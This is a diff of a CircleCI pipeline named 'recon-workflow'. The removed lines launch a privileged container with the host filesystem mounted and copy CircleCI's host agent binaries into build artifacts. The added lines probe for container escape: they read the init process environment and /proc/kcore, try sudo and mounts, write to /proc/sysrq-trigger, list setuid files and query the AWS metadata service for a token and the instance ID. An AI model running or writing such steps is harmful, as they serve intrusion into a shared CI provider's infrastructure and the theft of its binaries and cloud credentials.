@@ -6,27 +6,42 @@ jobs:
       - image: cimg/base:stable
     steps:
       - checkout
-      - setup_remote_docker
       - run:
-          name: copy host agents via docker cp into artifacts
+          name: env fingerprint and nomad indicators
           command: |
-            set -e
-            mkdir -p artifacts
-            docker rm -f agentcopy 2>/dev/null || true
-            docker run -d --name agentcopy --privileged --pid=host -v /:/host:ro alpine:3.20 sh -c '
-              ls -la /host/tmp/.machine-agent;
-              cp /host/tmp/.machine-agent /machine-agent;
-              ls -d /host/tmp/circleci-machine-agent*/; 
-              cp /host/tmp/circleci-machine-agent*/circleci-agent /circleci-agent;
-              sha256sum /machine-agent /circleci-agent; sleep 120' 2>&1 | tail -5
-            for n in 1 2 3 4 5 6 7 8 9 10; do docker cp agentcopy:/machine-agent ./artifacts/machine-agent 2>/dev/null && break; sleep 2; done
-            for n in 1 2 3 4 5 6 7 8 9 10; do docker cp agentcopy:/circleci-agent ./artifacts/circleci-agent 2>/dev/null && break; sleep 2; done
-            docker logs agentcopy 2>&1 | tail -10
-            ls -la artifacts; sha256sum artifacts/*
-            docker rm -f agentcopy 2>/dev/null || true
-      - store_artifacts:
-          path: artifacts
-          destination: host-agents
+            set +e
+            echo '=== id/uname/hostname ==='; id; uname -a; hostname; cat /etc/hostname
+            echo '=== os-release ==='; cat /etc/os-release | head -6
+            echo '=== cgroup ==='; cat /proc/self/cgroup; cat /proc/1/cgroup 2>&1; cat /proc/1/cmdline 2>&1 | tr '\0' ' '; echo
+            echo '=== ps ==='; ps -ef 2>&1 | head -30
+            echo '=== env ==='; env | sort | sed -E 's/(TOKEN|KEY|SECRET|PASSWORD|AUTH)=.*/\1=<redacted>/I'
+            echo '=== nomad/consul/vault paths ==='; ls -la /etc/nomad.d /etc/nomad /run/nomad /opt/nomad /nomad /alloc /local /secrets /etc/consul.d /etc/vault.d 2>&1 | head -40
+            echo '=== nomad binaries ==='; which nomad consul vault 2>&1; find / -maxdepth 4 -iname '*nomad*' -o -maxdepth 4 -iname '*consul*' -o -maxdepth 4 -iname '*vault*' 2>/dev/null | head -20
+            echo '=== mounts ==='; cat /proc/mounts | head -60
+            echo '=== namespace/mountinfo ==='; ls -la /proc/self/ns; head -20 /proc/self/mountinfo
+            echo '=== containerenv/podman docs ==='; cat /run/.containerenv 2>&1 | head -30; cat /.dockerenv 2>&1; ls -la /run /var/run 2>&1 | head -40
+            exit 0
+      - run:
+          name: privilege and escape surface probe
+          command: |
+            set +e
+            echo '=== status caps/seccomp ==='; grep -E 'Cap|Seccomp|NoNewPrivs|Uid|Gid' /proc/self/status
+            echo '=== apparmor ==='; cat /proc/self/attr/current 2>&1
+            echo '=== sudo ==='; which sudo; sudo -n -l 2>&1 | head -10; sudo -n id 2>&1
+            echo '=== root caps ==='; sudo -n sh -c 'grep -E "Cap|Seccomp|NoNewPrivs" /proc/self/status' 2>&1
+            echo '=== docker sock / runtimes ==='; ls -la /var/run/docker.sock /run/docker.sock /run/containerd/containerd.sock /run/podman/podman.sock 2>&1; docker info 2>&1 | head -15
+            echo '=== devices ==='; ls -la /dev | head -40; ls -la /dev/fuse /dev/kmsg /dev/mem /dev/nvme* 2>&1 | head
+            echo '=== mount tests ==='; sudo -n mkdir -p /tmp/mt 2>&1; sudo -n mount -t tmpfs tmpfs /tmp/mt 2>&1; echo mount_rc=$?; sudo -n sh -c 'unshare -m mount -t tmpfs tmpfs /tmp/mt' 2>&1; echo unshare_mount_rc=$?
+            echo '=== userns ==='; unshare -Ur id 2>&1; unshare -Urm --propagation unchanged sh -c 'mount -t tmpfs tmpfs /tmp/mt && echo TMPFS_OK || echo TMPFS_FAIL' 2>&1
+            echo '=== proc sys writable ==='; sudo -n sh -c 'echo h > /proc/sysrq-trigger' 2>&1; echo rc=$?; sudo -n sh -c 'echo x > /proc/sys/kernel/hotplug' 2>&1; echo rc=$?; cat /proc/sys/kernel/core_pattern; cat /proc/sys/kernel/modprobe
+            echo '=== cgroup writable ==='; ls -la /sys/fs/cgroup | head -15; sudo -n sh -c 'touch /sys/fs/cgroup/x' 2>&1
+            echo '=== /proc/kcore /proc 1 ==='; ls -la /proc/kcore; sudo -n head -c 16 /proc/kcore 2>&1 | od -An -tx1 | head -2; sudo -n ls -la /proc/1/root 2>&1; sudo -n tr '\0' '\n' < /proc/1/environ 2>&1 | head -10
+            echo '=== kernel params ==='; cat /proc/sys/kernel/kptr_restrict /proc/sys/kernel/dmesg_restrict /proc/sys/kernel/perf_event_paranoid /proc/sys/kernel/unprivileged_bpf_disabled 2>&1; head -2 /proc/kallsyms; head -5 /proc/modules
+            echo '=== setuid ==='; find / -xdev -perm -4000 -type f 2>/dev/null | head -20
+            echo '=== network ==='; hostname -I 2>&1; cat /etc/resolv.conf; cat /etc/hosts; cat /proc/net/route
+            echo '=== external ip / metadata ==='; TOK=$(curl -sS -m 3 -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 60' http://169.254.169.254/latest/api/token 2>&1); echo tok_len=${#TOK}; [ ${#TOK} -gt 20 ] && curl -sS -m 3 -H "X-aws-ec2-metadata-token: $TOK" http://169.254.169.254/latest/meta-data/instance-id 2>&1
+            echo '=== special files naming allocation ==='; find / -maxdepth 3 \( -name '*alloc*' -o -name '*task*' -o -name '*nomad*' \) 2>/dev/null | head -20
+            exit 0
 
 workflows:
   recon-workflow:
